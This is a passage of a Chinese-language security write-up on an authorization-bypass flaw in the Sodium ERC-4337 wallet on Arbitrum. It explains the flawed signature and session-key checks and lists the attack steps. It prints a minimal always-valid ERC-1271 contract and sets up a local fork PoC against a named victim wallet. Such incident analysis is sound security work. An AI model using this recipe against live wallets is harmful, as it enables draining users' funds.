checkValidSodiumSignature(</span><br><span class="line">        ethHash,</span><br><span class="line">        userOp.signature</span><br><span class="line">    );</span><br><span class="line"></span><br><span class="line">    if (!valid) &#123;</span><br><span class="line">        return 1;</span><br><span class="line">    &#125;</span><br><span class="line">    // 随后按 methodId 进入 executeWithSodiumAuthSession 等分支</span><br></pre></td></tr></table></figure>
+
+<h4 id="3-2-2-checkValidSodiumSignature验证了什么"><a href="#3-2-2-checkValidSodiumSignature验证了什么" class="headerlink" title="3.2.2 checkValidSodiumSignature验证了什么"></a>3.2.2 checkValidSodiumSignature验证了什么</h4><p><img src="/lab/sodium-erc4337/picture/3.2.2.png" alt="checkValidSodiumSignature"></p>
+<p><code>_validateSignature</code> 将当前 UserOperation 的 <code>ethHash</code> 和完整的 <code>userOp.signature</code> 传给 <code>checkValidSodiumSignature</code>。后者首先读取 <code>_signature</code> 的第一个字节作为 <code>sigType</code>，再按照该类型解析余下字段：</p>
+<ul>
+<li><code>sigType == 0x01</code>：直接签名，编码为 <code>{0x01}{signer}{signatureBytes}</code>；</li>
+<li><code>sigType == 0x02</code>：委托签名，编码为 <code>{0x02}{abi.encode(trustee, signer, delegateExpires, signature, delegateproof)}</code>；</li>
+<li>其他值：不属于支持的签名格式，返回 <code>valid == false</code>。</li>
+</ul>
+<p>这里的 <code>_signature</code> 是 UserOperation 携带的完整签名封装。<code>sigType</code> 决定如何解释封装中的剩余字节；<code>signer</code> 是函数最终返回给 <code>_validateSignature</code> 的授权主体。两种格式的区别在于：<code>0x01</code> 中 <code>signer</code> 直接签署当前 UserOperation，<code>0x02</code> 中 <code>signer</code> 授权 <code>trustee</code>，再由 <code>trustee</code> 签署当前 UserOperation。</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br></pre></td><td class="code"><pre><span class="line">function checkValidSodiumSignature(</span><br><span class="line">    bytes32 _hash,</span><br><span class="line">    bytes calldata _signature</span><br><span class="line">) public view returns (bool valid, address signer, address trustee) &#123;</span><br><span class="line">    bytes1 sigType = bytes1(_signature[:1]);</span><br><span class="line"></span><br><span class="line">    // &#123;0x01&#125;&#123;signer&#125;&#123;signature&#125;</span><br><span class="line">    if (sigType == 0x01) &#123;</span><br><span class="line">        bytes memory addressBytes = _signature[1:21];</span><br><span class="line">        bytes memory signatureBytes = _signature[21:];</span><br><span class="line">        assembly &#123;</span><br><span class="line">            signer := mload(add(addressBytes, 20))</span><br><span class="line">        &#125;</span><br><span class="line">        valid = SignatureChecker.isValidSignatureNow(</span><br><span class="line">            signer,</span><br><span class="line">            _hash,</span><br><span class="line">            signatureBytes</span><br><span class="line">        );</span><br><span class="line"></span><br><span class="line">    // &#123;0x02&#125;&#123;trustee&#125;&#123;signer&#125;&#123;delegateExpires&#125;&#123;signature&#125;&#123;delegateproof&#125;</span><br><span class="line">    &#125; else if (sigType == 0x02) &#123;</span><br><span class="line">        uint64 delegateExpires;</span><br><span class="line">        bytes memory signature;</span><br><span class="line">        bytes memory delegateproof;</span><br><span class="line"></span><br><span class="line">        (trustee, signer, delegateExpires, signature, delegateproof) =</span><br><span class="line">            abi.decode(</span><br><span class="line">                _signature[1:],</span><br><span class="line">                (address, address, uint64, bytes, bytes)</span><br><span class="line">            );</span><br><span class="line"></span><br><span class="line">        // 省略有效期检查和两项签名验证</span><br><span class="line">    &#125; else &#123;</span><br><span class="line">        valid = false;</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>在 <code>0x01</code> 路径中，<code>signer</code> 地址和 <code>signatureBytes</code> 都取自完整的 <code>_signature</code>：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">_signature</span><br><span class="line">├── sigType          _signature[0]      = 0x01</span><br><span class="line">├── signer           _signature[1:21]</span><br><span class="line">└── signatureBytes   _signature[21:]</span><br></pre></td></tr></table></figure>
+
+<p>合约随后调用 <code>SignatureChecker.isValidSignatureNow(signer, _hash, signatureBytes)</code>，检查指定的 <code>signer</code> 是否认可当前 UserOperation 哈希。此处从 <code>_signature</code> 中读取 <code>signer</code> 只是确定“要验证哪个地址”，并不证明 Sodium 钱包已经信任或授权该地址。</p>
+<p><code>SignatureChecker.isValidSignatureNow</code> 的第一个参数虽然也命名为 <code>signer</code>，但更准确地说，它是本次签名验证的<strong>目标地址</strong>。该目标地址可以是 EOA，也可以是 ERC-1271 合约：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br></pre></td><td class="code"><pre><span class="line">function isValidSignatureNow(</span><br><span class="line">    address signer,</span><br><span class="line">    bytes32 hash,</span><br><span class="line">    bytes memory signature</span><br><span class="line">) internal view returns (bool) &#123;</span><br><span class="line">    (address recovered, ECDSA.RecoverError error) =</span><br><span class="line">        ECDSA.tryRecover(hash, signature);</span><br><span class="line"></span><br><span class="line">    if (error == ECDSA.RecoverError.NoError &amp;&amp; recovered == signer) &#123;</span><br><span class="line">        return true;</span><br><span class="line">    &#125;</span><br><span class="line"></span><br><span class="line">    (bool success, bytes memory result) = signer.staticcall(</span><br><span class="line">        abi.encodeWithSelector(</span><br><span class="line">            IERC1271.isValidSignature.selector,</span><br><span class="line">            hash,</span><br><span class="line">            signature</span><br><span class="line">        )</span><br><span class="line">    );</span><br><span class="line"></span><br><span class="line">    return (</span><br><span class="line">        success &amp;&amp;</span><br><span class="line">        result.length == 32 &amp;&amp;</span><br><span class="line">        abi.decode(result, (bytes32)) ==</span><br><span class="line">            bytes32(IERC1271.isValidSignature.selector)</span><br><span class="line">    );</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>如果签名能够恢复出与目标地址相同的地址，验证通过；这通常对应 EOA 签名。如果不能通过该方式验证，函数会把目标地址作为 ERC-1271 合约调用其 <code>isValidSignature</code>，并检查返回的 magic value。因此，<code>signer</code> 不是“与 EOA 或 ERC-1271 并列的概念”：<code>signer</code> 是地址在签名关系中的角色，而 EOA&#x2F;ERC-1271 描述该地址采用哪种验证机制。</p>
+<p>由此，<code>0x01</code> 路径建立的关系是：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">signer ──签署──&gt; 当前 UserOperation 的 _hash</span><br></pre></td></tr></table></figure>
+
+<p>无论 <code>signer</code> 是 EOA 还是 ERC-1271 合约，该分支都正确完成了它的局部职责：<strong>验证指定地址是否认可当前 UserOperation 的哈希</strong>。即使某个 ERC-1271 合约对任意输入都返回 magic value，<code>SignatureChecker</code> 据此返回 <code>true</code> 仍符合这一签名接口的语义——该合约确实声明自己认可这份签名。至于钱包是否信任这个合约地址，并不属于该签名检查所能回答的问题。</p>
+<p>在 <code>0x02</code> 路径中，<code>_signature[1:]</code> 被 ABI 解码为五个字段：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">signer</span><br><span class="line">  └── 使用 delegateproof 授权 trustee，授权持续到 delegateExpires</span><br><span class="line"></span><br><span class="line">trustee</span><br><span class="line">  └── 使用 signature 签署当前 UserOperation 的 _hash</span><br></pre></td></tr></table></figure>
+
+<p>函数先检查 <code>delegateExpires</code> 尚未过期，再根据 <code>trustee</code> 和 <code>delegateExpires</code> 计算委托授权的 <code>dataHash</code>：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line">bytes32 dataHash = _hashTypedData(</span><br><span class="line">    keccak256(</span><br><span class="line">        abi.encode(</span><br><span class="line">            _DELEGATE_AURH_TYPEHASH,</span><br><span class="line">            trustee,</span><br><span class="line">            delegateExpires</span><br><span class="line">        )</span><br><span class="line">    )</span><br><span class="line">);</span><br></pre></td></tr></table></figure>
+
+<p>随后分别验证两项签名：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line">bool delegateValid = SignatureChecker.isValidSignatureNow(</span><br><span class="line">    signer,</span><br><span class="line">    dataHash,</span><br><span class="line">    delegateproof</span><br><span class="line">);</span><br><span class="line">bool trusteeValid = SignatureChecker.isValidSignatureNow(</span><br><span class="line">    trustee,</span><br><span class="line">    _hash,</span><br><span class="line">    signature</span><br><span class="line">);</span><br><span class="line">valid = delegateValid &amp;&amp; trusteeValid;</span><br></pre></td></tr></table></figure>
+
+<p>第一项检查证明 <code>signer</code> 认可“由 <code>trustee</code> 在指定期限内代签”的委托关系；第二项检查证明 <code>trustee</code> 认可当前 UserOperation。只有两项检查同时成立，委托签名才有效：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">signer ──delegateproof──&gt; trustee</span><br><span class="line">trustee ──signature─────&gt; 当前 UserOperation</span><br></pre></td></tr></table></figure>
+
+<p>这里的 <code>signer</code> 和 <code>trustee</code> 都可能是 EOA，也都可能是 ERC-1271 合约。二者的区别是签名关系中的角色，而不是账户类型：<code>signer</code> 是委托授权方，<code>trustee</code> 是实际签署当前 UserOperation 的受托方。</p>
+<p>因此，两条路径最终返回的 <code>signer</code> 含义是一致的：它都是 <code>_validateSignature</code> 后续用于进行业务字段绑定的授权主体。区别仅在于，<code>0x01</code> 由它直接签署 UserOperation，<code>0x02</code> 则由它授权 <code>trustee</code> 代签。<code>checkValidSodiumSignature</code> 正确完成的局部职责是验证上述直接或委托签名链是否成立。</p>
+<h4 id="3-2-3-executeWithSodiumAuthSession分支的验证条件"><a href="#3-2-3-executeWithSodiumAuthSession分支的验证条件" class="headerlink" title="3.2.3 executeWithSodiumAuthSession分支的验证条件"></a>3.2.3 executeWithSodiumAuthSession分支的验证条件</h4><p><img src="/lab/sodium-erc4337/picture/3.2.3.png" alt="executeWithSodiumAuthSession分支的验证条件"></p>
+<p>通过签名有效性检查后，新增会话密钥分支从 <code>callData</code> 读取 <code>sessionKey</code>，将其与 <code>checkValidSodiumSignature</code> 返回的 <code>signer</code> 比较，并结合 <code>isSafe</code> 决定是否返回 <code>validationData == 0</code>（账户验证成功）：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><span class="line">if (methodId == this.executeWithSodiumAuthSession.selector) &#123;</span><br><span class="line">    address sessionKey;</span><br><span class="line">    bytes memory addressBytes = userOp.callData[16:36];</span><br><span class="line">    assembly &#123;</span><br><span class="line">        sessionKey := mload(add(addressBytes, 20))</span><br><span class="line">    &#125;</span><br><span class="line"></span><br><span class="line">    bool isSafe = _safeSession.owner == address(0);</span><br><span class="line">    IUserOperationValidator validator = internalReadUserOperationValidator();</span><br><span class="line">    if (!isSafe) &#123;</span><br><span class="line">        isSafe = validator.validateUserOp(userOp) &lt; 2;</span><br><span class="line">    &#125;</span><br><span class="line">    return sessionKey == signer &amp;&amp; isSafe ? 0 : 1;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p><code>sessionKey</code> 从 <code>userOp.callData</code> 编码的 <code>AddSession</code> 参数中解析，<code>signer</code> 则从 <code>userOp.signature</code> 的自定义签名载荷中解析并经过签名验证。<code>sessionKey == signer</code> 只完成二者之间的字段绑定，不能证明钱包的 operator 已授权新增该 session key。</p>
+<p>该分支的另一个条件是 <code>isSafe</code>。对普通、未进入找回流程的钱包，<code>_safeSession.owner == address(0)</code>，所以 <code>isSafe</code> 直接为 <code>true</code>，后续 validator 不会被调用。此时分支只检查上述签名有效性和 <code>sessionKey == signer</code> 字段绑定，不检查代表钱包授权有效性的 <code>_authProof</code>。</p>
+<p>即使 <code>_safeSession.owner != address(0)</code>，后备的 <code>UserOperationValidator</code> 也不能建立授权关系。反编译显示，它会再次调用该钱包的 <code>checkValidSodiumSignature</code>，但不使用返回的 <code>valid</code> 布尔值；其实际返回逻辑等价于：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">(, address signer, ) = account.checkValidSodiumSignature(</span><br><span class="line">    ethSignedUserOpHash,</span><br><span class="line">    userOp.signature</span><br><span class="line">);</span><br><span class="line"></span><br><span class="line">return signer == BLOCKED_SIGNER_A || signer == BLOCKED_SIGNER_B ? 2 : 0;</span><br></pre></td></tr></table></figure>
+
+<p><code>BLOCKED_SIGNER_A</code>&#x2F;<code>BLOCKED_SIGNER_B</code> 是反编译还原出的两个硬编码地址：<code>0x828A30Dd05Fe26A7f633B2BceA71DfE10CcFA0a9</code>、<code>0x9DBfCcF9e524Bc122c8c56cA8b21787829D40c73</code>。Sodium 只在 <code>validator.validateUserOp(userOp) &lt; 2</code> 时放行。因此，只要 <code>signer</code> 不等于这两个硬编码地址，validator 就会返回 <code>0</code>。它实际上是一份 <code>signer</code> 黑名单，既不验证 operator 是否批准新增该 session key，也不检查 <code>_authProof</code>。</p>
+<p>所以该分支只完成了签名有效性检查、<code>sessionKey == signer</code> 字段绑定和 <code>isSafe</code> 策略判断，却没有证明钱包&#x2F;operator 同意新增该 session key。错误不在于 <code>checkValidSodiumSignature</code> 的签名有效性判断，而在于缺少钱包授权有效性时，代码仍把这些条件当成足以令账户验证成功的依据。</p>
+<h4 id="3-2-4-authProof不在-UserOperation-验证链路"><a href="#3-2-4-authProof不在-UserOperation-验证链路" class="headerlink" title="3.2.4 _authProof不在 UserOperation 验证链路"></a>3.2.4 _authProof不在 UserOperation 验证链路</h4><p><img src="/lab/sodium-erc4337/picture/3.2.4.png" alt="&#96;_authProof&#96; 不在 UserOperation 验证链路"></p>
+<p>真正能够证明该 <code>sessionKey</code> 对应的 <code>AddSession</code> 请求已经获得 operator 门限授权的，是 <code>validateAddSessionProof</code> 中验证的 <code>_authProof</code>。它出现在业务执行函数里：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">executeWithSodiumAuthSession</span><br><span class="line">    ↓</span><br><span class="line">validateAddSessionProof(_authProof)</span><br><span class="line">    ↓</span><br><span class="line">确认本次 AddSession 请求已获 operator 加权门限授权</span><br><span class="line">    ↓</span><br><span class="line">写入 session</span><br></pre></td></tr></table></figure>
+
+<p>而 <code>validateUserOp</code> 实际走的是：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br></pre></td><td class="code"><pre><span class="line">checkValidSodiumSignature</span><br><span class="line">    ↓</span><br><span class="line">签名有效性：</span><br><span class="line">    0x01：signer 认可当前 userOpHash</span><br><span class="line">    0x02：signer 授权 trustee，</span><br><span class="line">          且 trustee 认可当前 userOpHash</span><br><span class="line">    ↓</span><br><span class="line">sessionKey == signer</span><br><span class="line">    ↓</span><br><span class="line">证明待新增 sessionKey 与上述签名主体一致</span><br><span class="line">    ↓</span><br><span class="line">未检查 _authProof</span><br><span class="line">    ↓</span><br><span class="line">未证明钱包/operator 授权新增该 sessionKey</span><br><span class="line">    ↓</span><br><span class="line">仍返回 validationData == 0</span><br></pre></td></tr></table></figure>
+
+<p>这种安排可能源于如下职责划分：账户验证阶段先检查新 session key 一侧的签名有效性，执行阶段再验证 operator 的 <code>_authProof</code>，只有 proof 有效才把 session 写入存储。从单独保护“新增 session 状态”来看，执行函数中的 <code>validateAddSessionProof</code> 确实可以阻止无授权 session 被真正登记。</p>
+<p>但 Sodium 的账户验证并非没有副作用。<code>validateUserOp</code> 从 <code>_validateSignature</code> 取得 <code>validationData</code> 后，没有先判断其值，而是继续执行 <code>_payPrefund</code> 和 <code>_approvePaymasterToken</code>；如果最终返回 <code>1</code>，EntryPoint 随后会以 <code>AA24</code> 回滚整笔交易。漏洞场景中，<code>_validateSignature</code> 在尚未检查 <code>_authProof</code> 时返回 <code>0</code>，EntryPoint 因而把该 UserOperation 视为账户验证成功。之后即使业务执行因无效 proof 或 <code>callGasLimit == 0</code> 失败，也不能把已经返回的 <code>validationData == 0</code> 追溯改为账户验证失败，并且验证阶段产生的 prefund 支付、gas 结算或代币 allowance 可能继续生效。</p>
+<p>允许 <code>sessionKey</code> 是 ERC-1271 合约并不会妨碍 <code>_authProof</code> 在验证阶段被检查。<code>validateAddSessionProof</code> 验证的是 operator 是否批准特定的 <code>(sessionKey, sessionUniqueId, sessionExpires)</code>，其中 <code>sessionKey</code> 只是一个地址字段；该地址是 EOA 还是合约，不影响 operator 门限证明的验证。</p>
+<p>因此，问题不是开发者无法在验证阶段处理合约 signer，而是现有阶段划分只保护了“session 最终是否写入”，没有保护“账户是否应当向 EntryPoint 返回 <code>validationData == 0</code>”。对于一个会在验证阶段支付 prefund 或创建代币授权的账户，operator 对本次 <code>AddSession</code> 的授权必须在 <code>_validateSignature</code> 返回账户验证成功之前成为决定性条件。</p>
+<h3 id="3-3-漏洞根因"><a href="#3-3-漏洞根因" class="headerlink" title="3.3 漏洞根因"></a>3.3 漏洞根因</h3><p>3.2 已经分别说明了各项检查的作用：<code>checkValidSodiumSignature</code> 验证指定地址是否认可当前 UserOperation，<code>sessionKey == signer</code> 将该签名主体绑定到待新增的密钥，<code>isSafe</code> 只是恢复状态或外部风控策略的放行条件；真正用于证明本次 <code>AddSession</code> 已获得既有授权体系批准的，则是 <code>_authProof</code> 中的 operator 门限签名。</p>
+<p>根因可以概括为：</p>
+<blockquote>
+<p>Sodium 正确验证了待新增 session key 对当前 UserOperation 的认可，却在返回账户验证成功之前，没有确认钱包配置的 operator 授权体系已经批准新增这把密钥。</p>
+</blockquote>
+<p>具体来说，“签名有效性 + <code>sessionKey == signer</code>”只能证明待新增密钥的控制者认可当前请求，<code>isSafe</code> 也只是一项策略条件。三者都不能建立该密钥与钱包既有信任根之间的授权关系。然而，<code>_validateSignature</code> 将这些条件作为返回 <code>validationData == 0</code> 的充分条件，而真正能够建立该授权关系的 <code>_authProof</code> 直到 <code>executeWithSodiumAuthSession</code> 的执行阶段才被检查。</p>
+<p>因此，攻击者可以使用自己控制的密钥使账户验证成功，而无须先获得 operator 门限授权。账户验证成功后，钱包已经可能承担 prefund、gas 结算或产生代币 allowance；后续业务执行即使因 <code>_authProof</code> 无效或 gas 不足而失败，也不能将此前的账户验证结果追溯改为失败。</p>
+<p>这不是 ECDSA、ERC-1271 或 MPC 被破解，也不是 <code>checkValidSodiumSignature</code> 认错了签名主体，而是 Sodium 错误地把新密钥的控制证明作为账户验证成功的充分依据，并将来自既有信任根的授权检查推迟到了执行阶段。</p>
+<h3 id="3-4-为什么攻击者可以绕过正常权限"><a href="#3-4-为什么攻击者可以绕过正常权限" class="headerlink" title="3.4 为什么攻击者可以绕过正常权限"></a>3.4 为什么攻击者可以绕过正常权限</h3><p>攻击者无需经过官方 SDK，可以直接构造 UserOperation。具体做法是先部署一个 ERC-1271 合约，使 <code>isValidSignature</code> 对任意哈希和签名字节都恒定返回 magic value <code>0x1626ba7e</code>。随后：</p>
+<ol>
+<li>把该合约地址写入 <code>{0x01}{signer}{signature}</code> 中的 <code>signer</code>；</li>
+<li><code>SignatureChecker</code> 调用攻击者合约，攻击者合约返回有效；</li>
+<li>把同一地址写入 <code>AddSession.sessionKey</code>；</li>
+<li><code>sessionKey == signer</code> 成立；</li>
+<li>对从未走过账户找回流程的钱包，<code>_safeSession.owner == address(0)</code>，所以 <code>isSafe == true</code>；</li>
+<li><code>_validateSignature</code> 返回 <code>validationData == 0</code>，EntryPoint 将其解释为账户验证成功。</li>
+</ol>
+<p>在这个过程中，攻击者只需控制自己提供的待新增 session key，不需要钱包用户的私钥，不需要一把已经获得钱包授权的 session key，更不需要 operator 达到门限的 <code>_authProof</code>。正常权限体系没有被“攻破”，而是没有在账户返回 <code>validationData == 0</code> 前成为必要条件。</p>
+<p>攻击合约所需的 ERC-1271 行为极小：<code>SignatureChecker</code> 只要求被调用地址返回标准 magic value。下例是概念等价的最小实现，用于说明为何“攻击者自选的合约认可签名”不构成钱包授权证明：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line">contract AlwaysValid1271 &#123;</span><br><span class="line">    bytes4 internal constant MAGICVALUE = 0x1626ba7e;</span><br><span class="line"></span><br><span class="line">    function isValidSignature(bytes32, bytes calldata)</span><br><span class="line">        external</span><br><span class="line">        pure</span><br><span class="line">        returns (bytes4)</span><br><span class="line">    &#123;</span><br><span class="line">        return MAGICVALUE;</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<h3 id="3-5-从代码漏洞到可利用条件"><a href="#3-5-从代码漏洞到可利用条件" class="headerlink" title="3.5 从代码漏洞到可利用条件"></a>3.5 从代码漏洞到可利用条件</h3><p>仅有错误的返回值还不足以造成损失。漏洞转化为可利用攻击，还依赖以下条件：</p>
+<ol>
+<li><code>EntryPoint.handleOps</code> 可由任何地址调用，且 <code>beneficiary</code> 可由调用者指定。</li>
+<li>EntryPoint 信任账户返回的 <code>validationData</code>；返回 <code>0</code> 后不会触发 <code>AA24 signature error</code>。</li>
+<li>Sodium 在验证阶段执行 <code>_payPrefund(missingAccountFunds)</code>，会真实转移原生 ETH。</li>
+<li>Sodium 还执行 <code>_approvePaymasterToken(userOp)</code>，可能产生持久 ERC-20 allowance。</li>
+<li>验证和执行是独立阶段；验证已通过时，执行阶段失败不会撤销合法结算和已落地副作用。</li>
+<li>攻击者可控制 gas 参数、<code>paymasterAndData</code>、<code>callData</code> 和签名封装。</li>
+</ol>
+<p>因此，同一个钱包授权绕过漏洞可以连接到两条不同的资产出口：标准 ERC-4337 prefund 结算，以及 Sodium 自定义的 Paymaster 代币授权。</p>
+<p>Sodium 并不覆盖 <code>_payPrefund</code>，只在 <code>validateUserOp</code> 中调用它。<code>missingAccountFunds</code> 是 EntryPoint 算出的押金差额；账户收到后会立刻把等额原生 ETH 转给 EntryPoint。</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line">function validateUserOp(</span><br><span class="line">    UserOperation calldata userOp,</span><br><span class="line">    bytes32 userOpHash,</span><br><span class="line">    uint256 missingAccountFunds</span><br><span class="line">) external virtual override returns (uint256 validationData) &#123;</span><br><span class="line">    _requireFromEntryPoint();</span><br><span class="line">    validationData = _validateSignature(userOp, userOpHash);</span><br><span class="line">    _validateNonce(userOp.nonce);</span><br><span class="line">    _payPrefund(missingAccountFunds);</span><br><span class="line">    _approvePaymasterToken(userOp);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>转账实现来自继承的 <code>BaseAccount</code>：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line">function _payPrefund(uint256 missingAccountFunds) internal virtual &#123;</span><br><span class="line">    if (missingAccountFunds != 0) &#123;</span><br><span class="line">        (bool success, ) = payable(msg.sender).call&#123;</span><br><span class="line">            value: missingAccountFunds,</span><br><span class="line">            gas: type(uint256).max</span><br><span class="line">        &#125;(&quot;&quot;);</span><br><span class="line">        success; // 由 EntryPoint 后续检查 deposit 是否足额</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<h2 id="4-本地-fork-PoC-复现"><a href="#4-本地-fork-PoC-复现" class="headerlink" title="4. 本地 fork PoC 复现"></a>4. 本地 fork PoC 复现</h2><p>Foundry fork 固定在主攻击交易 <a target="_blank" rel="noopener" href="https://arbiscan.io/tx/0x738995176c3bbd22f8deabd7a1e6b89a044231781b39aa2f350897535e6d7bc1"><code>0x738995...6d7bc1</code></a> 的前一块 Arbitrum <code>483046804</code>，对即将被命中的真实钱包构造一条恶意 UserOperation：伪造 ERC-1271 signer 被接受，业务执行失败，session key 不会被登记，但受害者 ETH &#x2F; deposit 仍会减少，beneficiary 仍会收到结算。可运行的 Foundry 工程在 <a href="/lab/sodium-erc4337/poc/"><code>poc/</code></a>（<a href="/lab/sodium-erc4337/poc/foundry.toml"><code>foundry.toml</code></a>、<a href="/lab/sodium-erc4337/poc/remappings.txt"><code>remappings.txt</code></a> 指向同目录下的 <a href="/lab/sodium-erc4337/sodium/"><code>sodium/</code></a>）。主测文件为 <a href="/lab/sodium-erc4337/poc/test/SodiumPrefundDrain.t.sol"><code>poc/test/SodiumPrefundDrain.t.sol</code></a>。下面的命令在 <code>poc/</code> 中执行。</p>
+<h3 id="4-1-PoC-复现目标与环境"><a href="#4-1-PoC-复现目标与环境" class="headerlink" title="4.1 PoC 复现目标与环境"></a>4.1 PoC 复现目标与环境</h3><table>
+<thead>
+<tr>
+<th>项</th>
+<th>值</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Fork 区块</td>
+<td><code>483046804</code>（攻击交易所在块 <code>483046805</code> 的前一块）</td>
+</tr>
+<tr>
+<td>目标钱包</td>
+<td><code>0x65DE72bD1897B017C91f41c86de2B15873320804</code>（链上第一条受害钱包）</td>
+</tr>
+<tr>
+<td><code>Sodium.sol</code>（实现合约）</td>
+<td><code>0xb5BC46dF04dEe31D219E7664122e29EEd9506b8b</code></td>
+</tr>
+<tr>
+<td>EntryPoint</td>
+<td><code>0x5FF137D4b0FDCD49DcA30c7CF57E578a026d2789</code></td>
+</tr>
+<tr>
+<td>测试文件</td>
+<td><a href="/lab/sodium-erc4337/poc/test/SodiumPrefundDrain.t.sol"><code>poc/test/SodiumPrefundDrain.t.sol</code></a></td>
+</tr>
+<tr>
+<td>辅助合约</td>
+<td><a href="/lab/sodium-erc4337/poc/src/PoCHelpers.sol"><code>poc/src/PoCHelpers.sol</code></a>（<code>AlwaysValid1271</code> &#x2F; <code>Rejecting1271</code>）</td>
+</tr>
+</tbody></table>
+<p>边界：</p>
+<ul>
+<li>不向真实 Arbitrum 广播任何交易；所有写入仅发生在本地 Anvil fork overlay。</li>
+<li>不替换、不重新部署 EntryPoint、Sodium 实现、代理或 SodiumAuth。</li>
+<li>仅本地部署 <code>AlwaysValid1271</code> &#x2F; <code>Rejecting1271</code> 辅助合约。</li>
+<li>不批量操作 300 个钱包；只复现单个已有钱包的一条 UserOperation。</li>
+<li>主路径不改写受害者余额，以保留“攻击前真实状态”。定量对照测试因本地 cold fork 的 verificationGas 更高，才另行补足余额。</li>
+</ul>
+<p>需要 archive RPC，才能读到历史块 <code>483046804</code> 的代码与存储：</p>
